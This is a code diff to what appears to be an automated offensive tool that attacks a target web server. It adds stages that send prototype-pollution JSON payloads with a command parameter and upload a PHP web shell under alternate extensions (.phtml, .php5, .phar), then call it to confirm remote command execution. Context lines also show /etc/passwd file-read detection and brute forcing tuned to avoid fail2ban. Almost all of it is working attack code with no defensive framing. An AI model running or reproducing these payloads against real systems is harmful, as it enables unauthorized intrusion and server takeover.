@@ -130,6 +130,9 @@ async def crawl(target: str, port: int) -> dict:
         '/?p=profile', '/?p=settings', '/?p=dashboard', '/?p=debug',
         '/?page=admin', '/?page=tools', '/?page=config',
         '/?action=admin', '/?action=tools', '/?action=config',
+        # API endpoint patterns
+        '/api/config', '/api/merge', '/api/user', '/api/render',
+        '/api/health', '/api/eval', '/api/log', '/api/import',
         # WordPress REST API discovery
         '/wp-json/', '/wp-json/wp/v2/posts', '/wp-json/wp/v2/users',
         '/index.php?rest_route=/',  # Alternative REST route format
@@ -422,7 +425,65 @@ async def autonomous_attack(target: str, port: int) -> dict:
                 elif 'root:' in body and '/bin/' in body:
                     log(f'📁 File read via {param} on {path}', '93')
 
-    # 3g: Smart brute force on discovered services (avoids fail2ban)
+    # 3g: Prototype pollution via JSON POST
+    # Try on ALL paths — also probe POST-only endpoints that crawl missed
+    proto_paths = list(live.keys())
+    for extra in ['/api/config', '/api/merge', '/api/settings', '/config', '/merge']:
+        if extra not in proto_paths:
+            proto_paths.append(extra)
+    for path in proto_paths:
+            for pp_payload in [
+                '{"constructor":{"prototype":{"rce":true}}}',
+                '{"__proto__":{"admin":true}}',
+                '{"__proto__":{"role":"admin"}}',
+            ]:
+                try:
+                    import subprocess as _sp
+                    pp_result = _sp.run(
+                        ['curl', '-s', '-X', 'POST', f'http://{target}:{port}{path}?cmd=id',
+                         '-H', 'Content-Type: application/json', '-d', pp_payload],
+                        capture_output=True, text=True, timeout=8)
+                    if 'uid=' in pp_result.stdout:
+                        log(f'🔥 Prototype pollution → RCE! {path}', '91')
+                        rl_save()
+                        result['success'] = True
+                        result['chain'] = f'proto_pollution on {path}'
+                        result['duration'] = time.time() - start
+                        return result
+                except Exception as _e:
+                    pass
+
+    # 3h: File upload bypass (.phtml, .php5, .phar)
+    log('File upload bypass testing...', '96')
+    upload_paths = [p for p in live if 'upload' in p.lower()]
+    always_try = ['/?action=upload', '/upload', '/upload.php', '/api/upload', '/?p=upload']
+    for p in always_try:
+        if p not in upload_paths:
+            upload_paths.append(p)
+    log(f'  Upload paths to try: {upload_paths}', '90')
+    for path in upload_paths:
+            for ext in ['.phtml', '.php5', '.phar', '.inc']:
+                try:
+                    import subprocess as _sp
+                    shell_code = "<?php system($_GET['c']); ?>"
+                    fname = f'ares_shell{ext}'
+                    _upload = _sp.run(
+                        ['curl', '-s', '-X', 'POST', f'http://{target}:{port}{path}',
+                         '-F', f'file=@-;filename={fname};type=text/plain'],
+                        input=shell_code, capture_output=True, text=True, timeout=8)
+                    # Try to access the uploaded shell
+                    st, body, rce = await fetch(target, port, f'/uploads/{fname}?c=id')
+                    if rce:
+                        log(f'🔥 File upload bypass ({ext}) → RCE!', '91')
+                        rl_save()
+                        result['success'] = True
+                        result['chain'] = f'file_upload({ext}) → /uploads/{fname}'
+                        result['duration'] = time.time() - start
+                        return result
+                except:
+                    pass
+
+    # 3i: Smart brute force on discovered services (avoids fail2ban)
     log('Smart brute force (fail2ban safe)...', '96')
     try:
         from tools.red.smart_brute import SmartBrute
@@ -439,7 +500,7 @@ async def autonomous_attack(target: str, port: int) -> dict:
                     st, body, rce = await fetch(target, port, cmd_url)
                     if rce:
                         log(f'🔥 Brute → RCE! {cmd_url}', '91')
-                        save_learned_models()
+                        rl_save()
                         result.update({'success': True, 'chain': f'brute({http_result.username}) -> {cmd_url}',
                                       'duration': time.time() - start})
                         return result
